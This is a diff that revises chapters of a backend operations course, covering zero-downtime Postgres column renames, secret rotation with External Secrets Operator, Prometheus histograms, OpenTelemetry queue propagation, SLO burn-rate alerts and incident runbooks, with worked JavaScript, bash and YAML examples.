-- **Strength — zero downtime and safe rollback at every step** If v2 has an application bug during Phase 1 or Phase 2, rolling back to v1 works cleanly because the old column is still populated.
-- **Weakness — takes 3 PRs instead of 1** Developers dislike splitting a column rename into three deploys — until the first time a single-step `ALTER TABLE` locks `orders` for 9 minutes during peak checkout.
+- **Strength — zero downtime and safe rollback at every step** Until step 5, the old column always holds the current value, so rolling the code back is always safe.
+- **Weakness — several PRs instead of one** Splitting a column rename into three or four deploys feels slow — until the first time a single-step rename breaks every running Pod during peak checkout. If the only reason is a nicer name, consider renaming it in the code only.
 
 > **Warning**
 >
-> **In Postgres, always set `SET lock_timeout = '2s';` at the top of every migration.** Even a fast `ALTER TABLE ADD COLUMN` needs an `ACCESS EXCLUSIVE` lock for a millisecond; if a long-running analytics query is holding a read lock, your migration queues behind it — and *blocks every subsequent app query* behind your migration until it fails or completes!
+> **In Postgres, always set `SET lock_timeout = '2s';` at the top of every migration.** Even a fast `ALTER TABLE ADD COLUMN` needs an `ACCESS EXCLUSIVE` lock (nobody else may touch the table) for a millisecond; if a long-running analytics query is holding a read lock, your migration queues behind it — and *blocks every subsequent app query* behind your migration until it fails or completes!
 
 **Interview question**
 
-*Why can `ALTER TABLE orders ADD COLUMN discount INT NOT NULL DEFAULT 0` lock a table in older databases, and why is `SET lock_timeout = '2s'` still essential in modern Postgres 16?*
+*Why can `ALTER TABLE orders ADD COLUMN discount INT NOT NULL DEFAULT 0` lock a table in older databases, and why is `SET lock_timeout = '2s'` still essential in current Postgres versions?*
 
 Modern Postgres (11+) adds a column with a constant `DEFAULT` in O(1) metadata time without rewriting the table — *however*, `ALTER TABLE` still must acquire an `ACCESS EXCLUSIVE` lock briefly. If an open transaction is running a slow `SELECT` on `orders`, the `ALTER TABLE` waits in the lock queue, and every new `SELECT`/`INSERT` from your web servers queues *behind* the `ALTER TABLE`, causing a full site outage. Setting `lock_timeout = '2s'` makes the migration abort safely and retry instead of queueing production traffic.
 
 **Answer — batch backfill loop without locking the table**
+
+```javascript
+// Walk along the primary key: no OFFSET, and safe to stop and start again
+const rows = Array.from({ length: 2500 }, (_, i) => ({ id: i + 1, name: `user ${i + 1}`, full_name: null }));
+
+const backfillBatch = (afterId, size) => {
+  // UPDATE users SET full_name = name
+  //  WHERE id IN (SELECT id FROM users WHERE id > $1 AND full_name IS NULL ORDER BY id LIMIT $2)
+  // RETURNING id;
+  const batch = rows.filter((r) => r.id > afterId && r.full_name === null).slice(0, size);
+  batch.forEach((r) => (r.full_name = r.name));
+  return batch.at(-1)?.id ?? null;
+};
+
+let last = 0;
+for (let next; (next = backfillBatch(last, 1000)) !== null; last = next) {
+  console.log(`rows ${last + 1}..${next}`);     // in production: short pause here, watch replication lag
+}
+// rows 1..1000
+// rows 1001..2000
+// rows 2001..2500
+console.log("left:", rows.filter((r) => r.full_name === null).length);   // left: 0
+```
 
 ```python
 total_rows = 2500
@@ -2753,6 +4472,57 @@ for offset in range(0, total_rows, batch_size):
 # Batch 1: backfilled rows 1..1000
 # Batch 2: backfilled rows 1001..2000
 # Batch 3: backfilled rows 2001..2500
+```
+
+**Interview question**
+
+*During a rename from `name` to `full_name`, version 2 writes both columns and reads `COALESCE(full_name, name)`. The rollout takes 20 minutes. Afterwards some users complain: "I changed my name and the old one came back." No error in any log. Find the sequence of events.*
+
+1. **Minute 3**: Ada saves "Ada Lovelace". A *new* Pod handles it and writes both columns.
+2. **Minute 9**: Ada changes it to "Ada King". This time an *old* Pod handles it. Old code does not know the new column, so it updates only `name`.
+3. **Minute 10**: A new Pod shows the profile. `full_name` is not empty, so `COALESCE` returns the outdated "Ada Lovelace".
+4. **Later the damage becomes permanent**: the backfill skips the row because `full_name` is already filled, and finally `name` with the correct value is dropped.
+5. **Fix**: while old Pods run, `name` is the only truth. Read `name` in this phase. Before you switch the reads, run a repair: `UPDATE … SET full_name = name WHERE full_name IS DISTINCT FROM name`.
+6. **Alternative**: a database trigger that copies `name` to `full_name` on every write. Then it does not matter which version writes.
+
+**Answer — the bug in five SQL statements**
+
+```bash
+psql <<'SQL'
+CREATE TABLE users (id bigserial PRIMARY KEY, name text NOT NULL, full_name text);
+INSERT INTO users (name) VALUES ('Ada'), ('Grace');
+UPDATE users SET name = 'Ada Lovelace', full_name = 'Ada Lovelace' WHERE id = 1;   -- new Pod
+UPDATE users SET name = 'Ada King' WHERE id = 1;                                   -- old Pod
+SELECT id, name, full_name, COALESCE(full_name, name) AS shown FROM users ORDER BY id;
+SQL
+#  id |   name   |  full_name   |    shown
+# ----+----------+--------------+--------------
+#   1 | Ada King | Ada Lovelace | Ada Lovelace      <- wrong
+#   2 | Grace    |              | Grace
+```
+
+**Interview question**
+
+*Step 5 of the same migration: you deploy code that writes only `full_name`. Every sign-up now fails with `null value in column "name" of relation "users" violates not-null constraint`. Which step was forgotten, and what is the general check that finds such mistakes before production?*
+
+1. **The old column still has its rule.** `name` is `NOT NULL` and has no default. The new code does not fill it any more, so every `INSERT` fails. `UPDATE` statements still work, which is why a quick manual test looked fine.
+2. **Forgotten step**: `ALTER TABLE users ALTER COLUMN name DROP NOT NULL;` *before* the deploy that stops writing it. It is quick and safe.
+3. **Right now**: run this statement. It repairs the sign-up immediately, faster than a rollback.
+4. **General check**: in CI, run the tests of the *previous* release against the *new* schema, and the tests of the new release against the *old* schema. Both must pass, because both combinations exist in every rolling update.
+
+**Answer — the safe order of the last steps**
+
+```bash
+# 1. Make sure no row is missing the new value, then forbid empty values (two short locks instead of a long one)
+psql -c "ALTER TABLE users ADD CONSTRAINT users_full_name_nn NOT NULL full_name NOT VALID;"   # Postgres 18+
+psql -c "ALTER TABLE users VALIDATE CONSTRAINT users_full_name_nn;"
+# before 18: ADD CONSTRAINT … CHECK (full_name IS NOT NULL) NOT VALID, VALIDATE, then SET NOT NULL
+
+# 2. The old column becomes optional
+psql -c "ALTER TABLE users ALTER COLUMN name DROP NOT NULL;"
+
+# 3. Deploy the code that uses only full_name. Days later:
+psql -c "SET lock_timeout = '2s'; ALTER TABLE users DROP COLUMN name;"
 ```
 
 <a id="unit-8"></a>
@@ -2769,7 +4539,7 @@ Managing production secrets and zero-downtime key rotation, instrumenting servic
 - **Sync** `External Secrets Operator / Vault` <!-- great -->
 - **Rotation** `dual-active keys → swap → revoke` <!-- great -->
 
-In §12 you saw that Kubernetes `Secret` YAML is only base64-encoded. In production, secrets live in a dedicated secret manager (**AWS Secrets Manager**, **GCP Secret Manager**, **HashiCorp Vault**) and are synced into the cluster at runtime by **External Secrets Operator (ESO)** or mounted as an in-memory `tmpfs` volume via the **Secrets Store CSI Driver** — so Git only ever holds a *reference* (`secretKey: prod/orders/db-password`), never the secret itself.
+In §12 you saw that Kubernetes `Secret` YAML is only base64-encoded. In production, secrets live in a dedicated secret manager (**AWS Secrets Manager**, **GCP Secret Manager**, **HashiCorp Vault**) and are synced into the cluster at runtime by **External Secrets Operator (ESO)** or mounted as an in-memory `tmpfs` volume via the **Secrets Store CSI Driver** — so Git only ever holds a *reference* (`remoteRef.key: prod/orders/database`), never the secret itself.
 
 The hardest part of secrets is **zero-downtime rotation**. If you overwrite an API key or database password in place, every running Pod immediately starts failing authentication until restarted. Always rotate in three phases:
 
@@ -2787,7 +4557,7 @@ The hardest part of secrets is **zero-downtime rotation**. If you overwrite an A
 
 ```yaml
 # ExternalSecret — safe to commit to Git; syncs real value from AWS Secrets Manager
-apiVersion: external-secrets.io/v1beta1
+apiVersion: external-secrets.io/v1      # v1beta1 is no longer served by current versions
 kind: ExternalSecret
 metadata:
   name: orders-db-creds
@@ -2808,8 +4578,8 @@ spec:
 
 ```bash
 # Scan your Git repo for accidentally committed keys before pushing
-gitleaks detect --source . --no-banner
-# INF 0 leaks found
+gitleaks git --no-banner .        # the whole history; "gitleaks git --staged" in a pre-commit hook
+# INF no leaks found
 ```
 
 - **Strength — auditable access and painless rotation** Secret managers log every read, enforce IAM least privilege, and support automatic database credential rotation.
@@ -2819,6 +4589,16 @@ gitleaks detect --source . --no-banner
 >
 > **Never pass secrets as CLI arguments (`--password=xyz`) or bake them into `Dockerfile` `ENV`/`ARG`.** CLI arguments are visible to every process via `ps aux` and `/proc/<pid>/cmdline`.
 
+### Database passwords: two users, not two passwords
+
+An API key can exist twice. A database user normally has *one* password, and changing it locks out every Pod that still has the old one. The common solution is two users with the same rights:
+
+1. **Create `orders_a` and `orders_b`**, both members of the role `orders_app` that owns the permissions.
+2. **The application uses `orders_a`** today. `orders_b` is idle.
+3. **To rotate**: set a new password for `orders_b`, put user *and* password of `orders_b` into the secret store, roll the Pods.
+4. **When no session of `orders_a` is left** (`SELECT count(*) FROM pg_stat_activity WHERE usename = 'orders_a'`), change its password too. Next time the roles are swapped.
+5. **Better still, no password at all**: AWS RDS, Google Cloud SQL and Azure can check a short-lived token of the Pod's own identity. There is nothing left to rotate or to leak.
+
 **Interview question**
 
 *A developer accidentally pushed a Stripe production secret key to a private GitHub repo, noticed 30 seconds later, and ran `git commit --amend && git push --force`. Is the key safe?*
@@ -2826,6 +4606,28 @@ gitleaks detect --source . --no-banner
 No. Treat any secret that ever touched a remote Git server as permanently compromised: CI webhooks, GitHub's reflog/dangling commits, forks, or developer pulls may already have cached it. Immediately **revoke and rotate** the Stripe key first, then add pre-commit secret scanning (`gitleaks` / GitHub Push Protection) so it cannot happen again.
 
 **Answer — dual-key validation during rotation**
+
+```javascript
+import { createHash, timingSafeEqual } from "node:crypto";
+
+// The server stores only hashes, accepts old and new key for a while, and counts who uses which
+const hash = (key) => createHash("sha256").update(key).digest();
+const active = [
+  { id: "v1", hash: hash("demo-old-key"), uses: 0 },
+  { id: "v2", hash: hash("demo-new-key"), uses: 0 },
+];
+
+const authenticate = (key) => {
+  const presented = hash(key);
+  const match = active.find((k) => timingSafeEqual(k.hash, presented));
+  if (match) match.uses++;
+  return match?.id ?? null;
+};
+
+console.log(authenticate("demo-old-key"), authenticate("demo-new-key"), authenticate("wrong"));   // v1 v2 null
+const safeToRevoke = (id) => active.find((k) => k.id === id).uses === 0;    // look at the last 24 hours in reality
+console.log("revoke v1 now?", safeToRevoke("v1"));                          // revoke v1 now? false
+```
 
 ```python
 valid_keys = {"key_v1_old", "key_v2_new"}
@@ -2837,6 +4639,28 @@ print("Old pod auth:", authenticate("key_v1_old"))   # Old pod auth: True
 print("New pod auth:", authenticate("key_v2_new"))   # New pod auth: True
 ```
 
+**Interview question**
+
+*The security team rotates the database password in AWS Secrets Manager at 10:00 and deletes the old one. External Secrets Operator is installed with `refreshInterval: 1h`; the Pods read the password from an environment variable. When do errors start, when do they end, and what is wrong with the procedure?*
+
+1. **10:00**: the old password is invalid. Open connections keep working, because the database checks a password only when a connection is opened. So the first errors appear a little later, when the pool opens a new connection. That delay makes the cause hard to see.
+2. **Until 11:00**: ESO copies the new value into the Kubernetes Secret at its next refresh, up to an hour later.
+3. **After that still errors**: the Pods have the old value in their environment and never read it again. They recover only when they are replaced. Pods that crash and restart get the new value, so the picture is mixed.
+4. **What is wrong**: old and new were never valid at the same time. The correct order is issue → switch → *check that nobody uses the old one* → revoke.
+5. **Make the switch automatic**: a tool such as Stakater Reloader restarts a Deployment when its Secret changes, or mount the Secret as a file and let the pool read it for each new connection.
+
+**Answer — end the incident, then check who still uses the old user**
+
+```bash
+# Copy the new value now instead of waiting for the next refresh
+kubectl annotate externalsecret orders-db-creds -n prod force-sync="$(date +%s)" --overwrite
+kubectl rollout restart deployment/orders-api -n prod
+kubectl rollout status deployment/orders-api -n prod
+
+# Only when this list no longer shows the old user may it be disabled
+psql "$ADMIN_URL" -c "SELECT usename, count(*) FROM pg_stat_activity GROUP BY usename;"
+```
+
 <a id="37-logs-metrics"></a>
 
 ## 37. Observability I: Structured Logging & RED/USE Metrics
@@ -2845,9 +4669,9 @@ print("New pod auth:", authenticate("key_v2_new"))   # New pod auth: True
 - **Resources** `USE (Utilization, Saturation, Errors)` <!-- good -->
 - **Trap** `high-cardinality metric labels` <!-- bad -->
 
-In §15 you wrote structured JSON logs and tracked basic RED metrics. At production scale, two subtle details separate useful Prometheus metrics from broken ones:
+In §15 you wrote structured JSON logs and tracked basic RED metrics. **RED** describes a *service*: Rate, Errors, Duration. **USE** describes a *resource* such as a CPU, a disk, or a connection pool: **U**tilization (how busy, for example 18 of 20 connections in use), **S**aturation (how much work is waiting, for example 7 requests in the queue for a connection), and **E**rrors. Users feel RED; USE tells you why. At production scale, two details separate useful Prometheus metrics from broken ones:
 
-1. **Histograms over Averages**: Never alert on *average* latency. If 99 requests take 10 ms and 1 takes 5,000 ms, the average is a deceptive 60 ms while 1% of your users are timing out. Export a **Histogram** (`http_request_duration_seconds_bucket`) so Prometheus can compute true **p95** and **p99** quantiles across all Pods (`histogram_quantile(0.99, ...)`).
+1. **Histograms over Averages**: Never alert on *average* latency. If 99 requests take 10 ms and 1 takes 5,000 ms, the average is a deceptive 60 ms while 1% of your users are timing out. Export a **Histogram** (`http_request_duration_seconds_bucket`) so Prometheus can estimate **p95** and **p99** across all Pods (`histogram_quantile(0.99, ...)`). It is an estimate, because a classic histogram knows only how many requests fell into each bucket. Prometheus also has *native histograms* (no longer experimental since the 3.x releases) with many automatic buckets: more exact, cheaper, and no bucket limits to choose.
 2. **Cardinality discipline**: Every unique combination of metric label values creates a separate time series in Prometheus memory. Labels like `method="GET"`, `route="/orders/:id"`, and `status="200"` are bounded (tens of series). Putting raw `user_id` or unnormalized URLs (`/orders/847291`) in a metric label creates *millions* of time series and crashes your metrics server! Put high-cardinality IDs in **logs and traces**, never in metric labels.
 
 > **Analogy** 📊
@@ -2857,6 +4681,8 @@ In §15 you wrote structured JSON logs and tracked basic RED metrics. At product
 > Metrics are the ledger tallying orders by dish type (`pasta`, `salad`, `steak` — 10 rows). Putting each customer's phone number as a separate ledger column explodes the book into 100,000 pages; phone numbers belong on individual receipts (logs/traces).
 
 > **Interactive animation:** `observability-pillars` — rendered by the page script in the HTML version.
+
+> **Diagram:** `p99-average` — Ten Pods, one of them hot: the average of the p99 values is 99 ms, the real p99 is 900 ms. Nine Pods with 1 request/s at 10 ms, one with 1,000 requests/s at 900 ms, bars drawn to scale.
 
 ```python
 # Why p99 exposes tail latency that mean hides
@@ -2895,6 +4721,15 @@ Percentiles are not mathematically additive or averageable! If 9 idle Pods have 
 
 **Answer — calculate label cardinality explosion**
 
+```javascript
+const series = (labels) => Object.values(labels).reduce((a, b) => a * b, 1);
+
+const base = { method: 3, route: 10, status: 5 };
+console.log(series(base));                                 // 150
+console.log(series({ ...base, le: 12 }));                  // 1800      a histogram has one series per bucket
+console.log(series({ ...base, user_id: 50000 }));          // 7500000   one label ruins it
+```
+
 ```python
 safe_series = 3 * 10 * 5          # 3 methods * 10 routes * 5 status codes
 bad_series = safe_series * 50000  # adding 50,000 user_ids as a label!
@@ -2902,12 +4737,43 @@ print(f"Safe series: {safe_series} | With user_id label: {bad_series:,}")
 # Safe series: 150 | With user_id label: 7,500,000
 ```
 
+**Interview question**
+
+*The dashboard shows a p99 latency of exactly `2.5 s`, as a perfectly flat line, for days. Customers report waits of 20 seconds and more. The histogram has the buckets `0.1, 0.25, 0.5, 1, 2.5`. Why is the line flat, and why is it wrong?*
+
+1. **A classic histogram counts per bucket.** The highest limit is 2.5 s. Everything slower falls into the last bucket, `+Inf`, which has no upper end.
+2. **When the quantile falls into `+Inf`**, Prometheus cannot interpolate. It returns the highest known limit: 2.5. So the value means "2.5 seconds **or more**".
+3. **How to recognise it**: a flat line at a value that is exactly a bucket limit.
+4. **Fix**: add buckets above, up to your timeout (5, 10, 30), and put limits close to your target. If the SLO says 300 ms, there must be a bucket limit at exactly 0.3. Or switch to native histograms.
+5. **The opposite error exists too**: with wide buckets, a p99 "of 1.9 s" can be anything between 1 and 2.5 s.
+
+**Answer — how the estimate is made**
+
+```javascript
+// Cumulative counts, as in the _bucket series: how many requests took at most "le" seconds
+const quantile = (q, buckets) => {
+  const rank = q * buckets.at(-1).count;
+  const i = buckets.findIndex((b) => b.count >= rank);
+  if (buckets[i].le === Infinity) return buckets[i - 1].le;           // no upper end: return the last limit
+  const lower = i ? buckets[i - 1] : { le: 0, count: 0 };
+  const part = (rank - lower.count) / (buckets[i].count - lower.count);
+  return lower.le + (buckets[i].le - lower.le) * part;                // straight line inside the bucket
+};
+
+const ok = [[0.1, 600], [0.25, 900], [0.5, 980], [1, 995], [2.5, 1000], [Infinity, 1000]];
+const slow = [[0.1, 600], [0.25, 850], [0.5, 900], [1, 920], [2.5, 940], [Infinity, 1000]];
+const b = (rows) => rows.map(([le, count]) => ({ le, count }));
+
+console.log(quantile(0.99, b(ok)).toFixed(2));     // 0.83
+console.log(quantile(0.99, b(slow)).toFixed(2));   // 2.50      6% of the requests were slower than this
+```
+
 <a id="38-tracing-otel"></a>
 
 ## 38. Observability II: Distributed Tracing & OpenTelemetry
 
 - **Standard** `OpenTelemetry (OTel)` <!-- great -->
-- **Header** `traceparent` (W3C Trace Context) <!-- great -->
+- **Header** `traceparent (W3C Trace Context)` <!-- great -->
 - **Sampling** `head vs tail sampling` <!-- good -->
 
 When a checkout request hops through `gateway → orders → inventory → postgres → stripe` and takes 2.4 seconds, logs from five separate services cannot easily tell you *which hop* waited on what. **Distributed tracing** assigns one `trace_id` to the incoming request and creates a timed **span** for every network call, DB query, or queue job along the way, linked by `parent_span_id` into a waterfall flamegraph.
@@ -2941,6 +4807,23 @@ print("Sampled flag:", parts[3] == "01")   # Sampled flag: True
 >
 > **Inject `trace_id` into every structured JSON log line.** That single field lets you click straight from a failing log error into the full distributed waterfall trace across all microservices.
 
+### Instrumenting a Node.js service
+
+1. **Start without code changes.** The auto-instrumentation package patches the usual libraries (HTTP, Express, `pg`, Redis, Kafka). It must be loaded before your app.
+2. **Configure with environment variables**, so the image stays the same in every environment.
+3. **Add your own spans only where they answer a question**, for example around a price calculation. Put business values on spans as attributes (`order.id`), but no personal data.
+4. **Send to a Collector, not directly to a vendor.** The Collector removes sensitive attributes, samples, retries, and lets you change the vendor in one place.
+5. **Tail sampling needs all spans of a trace in one place.** With several Collectors, put a first layer in front that sends all spans with the same `trace_id` to the same second-layer Collector.
+
+```bash
+npm install @opentelemetry/api @opentelemetry/auto-instrumentations-node
+
+export OTEL_SERVICE_NAME=orders-api
+export OTEL_EXPORTER_OTLP_ENDPOINT=http://otel-collector:4318
+export OTEL_TRACES_SAMPLER=parentbased_traceidratio OTEL_TRACES_SAMPLER_ARG=0.1   # keep 10%
+node --require @opentelemetry/auto-instrumentations-node/register dist/server.js
+```
+
 **Interview question**
 
 *Why do high-traffic teams prefer tail-based sampling in the OpenTelemetry Collector over simple 1% head-based sampling?*
@@ -2967,6 +4850,48 @@ for t in samples:
 # Trace 19 -> keep=False
 ```
 
+**Interview question**
+
+*A trace shows `POST /orders` with all its database calls, 180 ms, everything green. The confirmation e-mail is sent by a worker that reads a queue. The worker has traces too, but they are separate: each starts with its own `trace_id`. How do you connect them, and why does it work for HTTP by itself?*
+
+1. **Context travels with the call.** Inside one process the SDK keeps the current span in an async context. For HTTP the instrumentation writes the header `traceparent` on the way out and reads it on the way in. That is why HTTP "just works".
+2. **A queue message has no automatic header.** Nobody copied the context into the message, so the worker finds nothing and starts a new trace.
+3. **Fix**: write the context into the message headers when you send (`propagation.inject`) and read it when you receive (`propagation.extract`). Many Kafka and AMQP instrumentations do it for you; for SQS or your own database queue check it.
+4. **When not to make it a child**: if one worker run handles 500 messages from 500 traces, it cannot have 500 parents. Use a *span link* to each producer instead.
+
+**Answer — carry the trace through a queue**
+
+```javascript
+import { context, propagation, trace } from "@opentelemetry/api";
+import { NodeSDK } from "@opentelemetry/sdk-node";
+
+new NodeSDK({ serviceName: "orders" }).start();          // sends spans to OTEL_EXPORTER_OTLP_ENDPOINT
+const tracer = trace.getTracer("orders");
+const queue = [];
+
+// Producer: copy the trace context into the message headers
+const producer = tracer.startActiveSpan("POST /orders", (span) => {
+  const headers = {};
+  propagation.inject(context.active(), headers);         // writes "traceparent"
+  queue.push({ headers, orderId: 4201 });
+  span.end();
+  return span.spanContext();
+});
+
+// Consumer, normally another process: continue the trace from the headers
+const message = queue.shift();
+const parent = propagation.extract(context.active(), message.headers);
+const consumer = tracer.startActiveSpan("send-confirmation", {}, parent, (span) => {
+  span.setAttribute("order.id", message.orderId);
+  span.end();
+  return span.spanContext();
+});
+
+console.log(Object.keys(message.headers));                                    // [ 'traceparent' ]
+console.log(consumer.traceId === producer.traceId);                           // true
+console.log(message.headers.traceparent.split("-")[2] === producer.spanId);   // true
+```
+
 <a id="39-slos-alerting"></a>
 
 ## 39. SLIs, SLOs, Error Budgets & Burn-Rate Alerting
@@ -2982,7 +4907,7 @@ for t in samples:
 2. **SLO (Service Level Objective)**: Your internal reliability target over a rolling window (e.g., `99.9%` over 30 days).
 3. **Error Budget**: `100% - SLO` (`0.1%` = **43.2 minutes** of full downtime per 30 days). While you have budget left, ship features rapidly; if an outage burns through your budget, pause risky launches and invest in reliability until the budget recovers.
 
-Alert on **SLO burn rate** (symptoms users feel), not raw infrastructure causes ("CPU > 80%"): if you are burning 14.4x your monthly error budget over 1 hour (2% of the entire month gone in 60 minutes), page the on-call engineer immediately; if CPU is 85% while latency and error rate are normal, nobody should wake up at 3 AM.
+Alert on **SLO burn rate** (symptoms users feel), not raw infrastructure causes ("CPU > 80%"): if errors arrive 14.4 times faster than the budget allows, one hour uses up 2% of the whole month's budget, so page the on-call engineer immediately; if CPU is 85% while latency and error rate are normal, nobody should wake up at 3 AM.
 
 > **Analogy** 💳
 >
@@ -2991,6 +4916,8 @@ Alert on **SLO burn rate** (symptoms users feel), not raw infrastructure causes 
 > Your SLO is your savings goal; your error budget is the monthly allowance you are *allowed* to spend on experiments, deploys, and minor hiccups. A burn-rate alert is your bank texting you: "At this rate, you'll spend your entire month's budget before lunch."
 
 > **Interactive animation:** `error-budget` — rendered by the page script in the HTML version.
+
+> **Diagram:** `burn-rate` — How long a 30-day budget lasts at different burn rates. 1× → 30 days; 3× → 10 days; 6× → 5 days; 14.4× → 50 hours. Bars drawn to scale with the reaction: nothing, ticket, page, page.
 
 ```python
 # Compute 30-day error budget in minutes for common SLO tiers
@@ -3011,6 +4938,34 @@ for slo in (99.0, 99.9, 99.95, 99.99):
 >
 > **Every single paging alert must be actionable and linked to a runbook.** If an alert fires three times in a week and the engineer just clicks "Acknowledge" and goes back to sleep, delete or tune the alert — noisy alerts guarantee a real outage gets ignored.
 
+### Two windows for one alert
+
+A single window has a weakness. With only one hour, the alert keeps ringing for up to an hour after the problem is fixed. With only five minutes, every short peak wakes somebody. The usual solution asks both questions at once: "Is it serious?" (long window) **and** "Is it still happening?" (short window).
+
+```yaml
+groups:
+  - name: checkout-slo          # SLO 99.9%, so the allowed error ratio is 0.001
+    rules:
+      - alert: CheckoutBudgetBurnFast
+        expr: |
+          job:checkout_errors:ratio_rate1h > (14.4 * 0.001)
+          and
+          job:checkout_errors:ratio_rate5m > (14.4 * 0.001)
+        labels: { severity: page }
+        annotations:
+          summary: "Checkout burns its error budget 14x too fast (2% of the month in one hour)"
+      - alert: CheckoutBudgetBurnSlow
+        expr: |
+          job:checkout_errors:ratio_rate6h > (6 * 0.001)
+          and
+          job:checkout_errors:ratio_rate30m > (6 * 0.001)
+        labels: { severity: page }
+        annotations:
+          summary: "Checkout burns its error budget 6x too fast (5% of the month in six hours)"
+```
+
+The names such as `job:checkout_errors:ratio_rate1h` are *recording rules*: Prometheus calculates `failed / all` for each window in advance, so the alert stays cheap.
+
 **Interview question**
 
 *What is the difference between an SLO and an SLA, and why should your internal SLO always be stricter than your external SLA?*
@@ -3019,6 +4974,18 @@ An **SLA (Service Level Agreement)** is a legal/business contract with customers
 
 **Answer — evaluate multi-window burn-rate alert**
 
+```javascript
+const SLO = 0.999;
+const burn = (errorRatio) => errorRatio / (1 - SLO);
+
+// page only if the long AND the short window are too high
+const page = ({ ratio1h, ratio5m }) => burn(ratio1h) >= 14.4 && burn(ratio5m) >= 14.4;
+
+console.log(page({ ratio1h: 0.015, ratio5m: 0.02 }));     // true    serious and still going on
+console.log(page({ ratio1h: 0.015, ratio5m: 0.0002 }));   // false   serious, but already fixed
+console.log(page({ ratio1h: 0.004, ratio5m: 0.05 }));     // false   a short peak
+```
+
 ```python
 slo = 0.999
 allowed_err = 1 - slo  # 0.001
@@ -3026,6 +4993,26 @@ current_1h_err = 0.015
 burn_rate = current_1h_err / allowed_err
 print(f"Burn rate: {burn_rate:.1f}x -> page={burn_rate >= 14.4}")
 # Burn rate: 15.0x -> page=True
+```
+
+**Interview question**
+
+*Your alert pages at a burn rate of 14.4. At the end of the month the error budget is completely used up, but nobody was ever paged. How is that possible, and which alerts were missing?*
+
+1. **The alert looks only for fast burning.** A constant burn rate of 2 never reaches 14.4, but it uses the 30-day budget in 15 days.
+2. **Typical sources of a slow burn**: one broken endpoint with little traffic, one unhealthy Pod out of thirty, a client version that sends invalid requests.
+3. **Missing alerts**: a slower and longer window for medium burning (6× over six hours), and a *ticket*, not a page, for a burn rate of 1 over three days. Nobody has to get up for it, but somebody must look at it on a working day.
+4. **Also missing**: a weekly look at the remaining budget. The number exists to steer decisions, not only to trigger alarms.
+
+**Answer — how long until the budget is gone?**
+
+```javascript
+const daysLeft = (burnRate, windowDays = 30) => windowDays / burnRate;
+for (const r of [1, 2, 6, 14.4]) console.log(`${r}x: ${daysLeft(r).toFixed(1)} days`, r >= 14.4 ? "-> page" : r >= 6 ? "-> page (6 h window)" : "-> ticket");
+// 1x: 30.0 days -> ticket
+// 2x: 15.0 days -> ticket
+// 6x: 5.0 days -> page (6 h window)
+// 14.4x: 2.1 days -> page
 ```
 
 <a id="40-incidents-postmortems"></a>
@@ -3039,7 +5026,7 @@ print(f"Burn rate: {burn_rate:.1f}x -> page={burn_rate >= 14.4}")
 Every production system eventually breaks. Great engineering teams are defined not by zero incidents, but by how calmly they **mitigate** and how permanently they **learn**:
 
 1. **Mitigate first, debug second**: If a deploy started 5 minutes before 500s spiked, **roll back immediately** (`kubectl rollout undo` / `git revert` / flip feature flag) *before* spending 40 minutes reading stack traces while customers are down. Capture a heap dump or logs first if needed, then restore service.
-2. **Clear roles for serious incidents**: One **Incident Commander (IC)** coordinates and keeps everyone focused; one **Comms Lead** updates status pages and stakeholders every 15 minutes so engineers aren't interrupted on Slack.
+2. **Clear roles for serious incidents**: One **Incident Commander (IC)** coordinates and keeps everyone focused; one **Operations Lead** is the only person who changes anything in production; one **Comms Lead** updates status pages and stakeholders every 15–30 minutes so engineers aren't interrupted on Slack. In a small team one person can hold two roles, but say aloud who has which.
 3. **Blameless postmortems**: Never write "Jane forgot to run the migration" as a root cause — humans always make mistakes. Ask *"Why did our system allow one human typo to cause an outage?"* and produce concrete systemic fixes (CI checks, guardrails, automated rollbacks, runbook updates).
 
 > **Analogy** ✈️
@@ -3066,6 +5053,25 @@ print(f"MTTD: {mttd}m | MTTR (user impact): {mttr}m")
 >
 > **Never write "Be more careful next time" as a postmortem action item.** "Be more careful" is not an engineering control — add a linter rule, a CI gate, a `prevent_destroy` guardrail, or a canary check instead.
 
+### A runbook that works at 3 AM
+
+A runbook is a short page linked from the alert. The reader is tired and may never have seen this service. Keep it to what this person needs in the first ten minutes:
+
+```text
+RUNBOOK  CheckoutBudgetBurnFast                         owner: team-payments
+1. What users see    checkout fails or takes longer than 5 s
+2. Check first       deploy in the last hour?   dashboard link / deployment list
+                     payment provider status    status page link
+3. Stop the damage   a) deploy is new       ->  kubectl argo rollouts undo checkout-api
+                     b) provider is down    ->  flag "checkout-payment-queue" ON
+                     c) database is full    ->  page the database on-call
+4. How you know it   error ratio (5 min) below 0.1% for 10 minutes
+   worked
+5. Escalate          after 20 minutes without improvement: page the team lead
+```
+
+Test it like code: let a new colleague follow it during a planned exercise. Every place where they ask a question is a bug in the runbook.
+
 **Interview question**
 
 *At 2:14 PM you deploy v2.8.0 of `checkout-api`. At 2:18 PM your SLO burn-rate alert fires: 5xx rate jumped from 0.05% to 8%. Walk through your first 5 minutes.*
@@ -3089,6 +5095,27 @@ for item, systemic in actions:
 # [SYSTEMIC] Add prevent_destroy = true lifecycle block to prod RDS
 ```
 
+**Interview question**
+
+*A deploy at 14:14 seems to cause errors. At 14:20 you roll back to the previous version. At 14:27 the error rate is still 8%. What do you check, and what do you say in the incident channel?*
+
+1. **Say it first**: "Rollback finished at 14:20, errors unchanged at 8%, so the deploy is probably not the only cause. Next check: what else changed. Next update at 14:40." This keeps ten people from guessing in ten directions.
+2. **Did the rollback really happen?** Look at the version that serves traffic, not at the command. GitOps may have put the new version back (§33), or the rollout is stuck.
+3. **Is there something the rollback did not undo?** A database migration, a feature flag, a changed ConfigMap or secret, bad data already written to a cache or a queue.
+4. **What else changed around 14:14?** Other teams' deploys, a certificate that expired, a quota, a cloud incident, a marketing mail that doubled the traffic. "After" does not mean "because of".
+5. **Switch the goal**: if you do not find the cause in a few minutes, reduce the damage in another way: turn off the feature, shed load, move traffic to another region.
+6. **For the postmortem**: note 14:27 as the moment when the first theory was wrong. Teams often lose the most time by staying with the first theory.
+
+**Answer — compare what runs with what should run**
+
+```bash
+kubectl get pods -l app=checkout-api -o custom-columns='POD:.metadata.name,IMAGE:.spec.containers[0].image,START:.status.startTime'
+# POD                             IMAGE                                  START
+# checkout-api-7d9c5b6f4-2x8kq    ghcr.io/acme/checkout@sha256:7d3e...   2026-12-08T14:15:02Z
+# checkout-api-7d9c5b6f4-9mz4t    ghcr.io/acme/checkout@sha256:7d3e...   2026-12-08T14:15:20Z
+# Start time 14:15 and not 14:20: these are still the Pods of the bad deploy. The rollback did not take effect.
+```
+
 <a id="41-supply-chain-security"></a>
 
 ## 41. DevSecOps & Supply-Chain Security
